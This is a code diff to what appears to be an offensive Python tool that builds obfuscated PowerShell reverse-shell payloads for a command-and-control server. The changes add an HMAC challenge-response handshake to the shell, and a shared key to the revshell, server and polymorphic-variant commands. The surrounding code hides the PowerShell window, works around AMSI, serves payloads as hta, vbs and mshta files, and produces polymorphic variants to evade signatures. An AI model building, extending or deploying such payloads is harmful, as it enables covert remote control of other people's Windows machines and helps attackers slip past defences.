@@ -82,6 +82,7 @@ def get_args():
     rev.add_argument("--enc-b64",     action="store_true", help="Hide IP/port in base64 inside payload")
     rev.add_argument("--keep-pwd",    action="store_true", help="Show CWD in prompt (may trigger AMSI)")
     rev.add_argument("--do-not-hide", action="store_true", help="Omit -NoP -sta -NonI -W Hidden")
+    rev.add_argument("--key",          default="snapec2_secret", help="HMAC shared key (must match C2 --key)")
     rev.add_argument("-v", "--verbose", action="store_true", help="Show decoded payload before encoding")
     rev.add_argument("--no-banner",   action="store_true")
 
@@ -96,6 +97,7 @@ def get_args():
     srv.add_argument("-l", "--layers", type=int, default=1, choices=[1, 2, 3])
     srv.add_argument("-f", "--format", default="powershell",
                      choices=["powershell", "cmd", "hta", "vbs", "mshta"])
+    srv.add_argument("--key",          default="snapec2_secret", help="HMAC shared key (must match C2 --key)")
     srv.add_argument("--enc-b64",     action="store_true")
     srv.add_argument("--keep-pwd",    action="store_true")
     srv.add_argument("--keep-file",   action="store_true", help="Keep payload file after serving")
@@ -109,6 +111,7 @@ def get_args():
     poly.add_argument("-p", "--port", type=int, required=True)
     poly.add_argument("-n", "--count", type=int, default=3, help="Number of variants (default: 3)")
     poly.add_argument("-l", "--layers", type=int, default=1, choices=[1, 2, 3])
+    poly.add_argument("--key",         default="snapec2_secret", help="HMAC shared key (must match C2 --key)")
     poly.add_argument("--enc-b64",   action="store_true")
     poly.add_argument("--keep-pwd",  action="store_true")
     poly.add_argument("-v", "--verbose", action="store_true")
@@ -119,6 +122,22 @@ def get_args():
 SHELL = (
     "$client = New-Object System.Net.Sockets.TCPClient('__IP__',__PORT__);"
     "$stream = $client.GetStream();"
+    "$zln='';"
+    "$zb1=New-Object byte[] 1;"
+    "while($stream.Read($zb1,0,1)-gt 0){"
+    "if($zb1[0]-eq 10){break};"
+    "if($zb1[0]-ne 13){$zln+=[char]$zb1[0]};"
+    "$null};"
+    "if($zln -match '^CHALLENGE:(.+):(.+)$'){"
+    "$znc=$Matches[1];$zts=$Matches[2];"
+    "$zk=[System.Text.Encoding]::UTF8.GetBytes('__KEY__');"
+    "$zm=[System.Text.Encoding]::UTF8.GetBytes($znc+$zts);"
+    "$zho=New-Object System.Security.Cryptography.HMACSHA256;"
+    "$zho.Key=$zk;"
+    "$zhr=[BitConverter]::ToString($zho.ComputeHash($zm)).Replace('-','').ToLower();"
+    "$zrb=[System.Text.Encoding]::ASCII.GetBytes('RESPONSE:'+$zhr+[char]10);"
+    "$stream.Write($zrb,0,$zrb.Length);$stream.Flush()"
+    "}else{$client.Close();exit};"
     "[byte[]]$bytes = 0..65535|%{0};"
     "while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){"
     "$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes, 0, $i);"
@@ -137,7 +156,7 @@ def to_b64(text) -> str:
 def to_enc(ps_code: str) -> str:
     return base64.b64encode(ps_code.encode("utf-16le")).decode()
 
-def build_raw(ip: str, port: int, keep_pwd: bool, enc_b64: bool) -> str:
+def build_raw(ip: str, port: int, keep_pwd: bool, enc_b64: bool, key: str = "snapec2_secret") -> str:
     prompt = "PS $(pwd)> " if keep_pwd else "PS> "
 
     if enc_b64:
@@ -153,7 +172,7 @@ def build_raw(ip: str, port: int, keep_pwd: bool, enc_b64: bool) -> str:
     else:
         raw = SHELL.replace("__IP__", ip).replace("__PORT__", str(port))
 
-    return raw.replace("__PROMPT__", prompt)
+    return raw.replace("__PROMPT__", prompt).replace("__KEY__", key)
 
 MINIMAL = {
     "$sendback2": "$sb2",
@@ -357,8 +376,8 @@ def run_server(port: int, filepath: str, keep: bool):
             print(f"\n{INFO} Deleted {C['c']}{os.path.basename(filepath)!r}{C['R']}")
 
 
-def make_payload(ip, port, profile, layers, keep_pwd, enc_b64, verbose, do_not_hide, fmt):
-    raw = build_raw(ip, port, keep_pwd, enc_b64)
+def make_payload(ip, port, profile, layers, keep_pwd, enc_b64, verbose, do_not_hide, fmt, key="snapec2_secret"):
+    raw = build_raw(ip, port, keep_pwd, enc_b64, key)
 
     obf = obfuscate(raw, profile)
 
@@ -384,7 +403,7 @@ def cmd_revshell(args):
         args.attacker_ip, args.port,
         args.obf_profile, args.layers,
         args.keep_pwd, args.enc_b64,
-        args.verbose, args.do_not_hide, args.format
+        args.verbose, args.do_not_hide, args.format, args.key
     )
     print_result(final, args.port, fmt, layers, profile)
 
@@ -393,7 +412,7 @@ def cmd_server(args):
     fname = args.outfile or ("svc_" + "".join(random.choices(string.ascii_lowercase, k=6)) + ".ps1")
     args.outfile = fname
 
-    raw = build_raw(args.attacker_ip, args.port, args.keep_pwd, args.enc_b64)
+    raw = build_raw(args.attacker_ip, args.port, args.keep_pwd, args.enc_b64, args.key)
     obf = obfuscate(raw, args.obf_profile)
 
     if not verify(obf):
@@ -425,7 +444,7 @@ def cmd_polymorph(args):
             args.attacker_ip, args.port,
             profile, args.layers,
             args.keep_pwd, args.enc_b64,
-            args.verbose, False, "powershell"
+            args.verbose, False, "powershell", args.key
         )
         fp = hashlib.md5(final.encode()).hexdigest()[:8].upper()
         print(f"{C['c']}── Variant {i}  profile={profile}  layers={layers}  FP:{fp}  {'─'*28}{C['R']}")
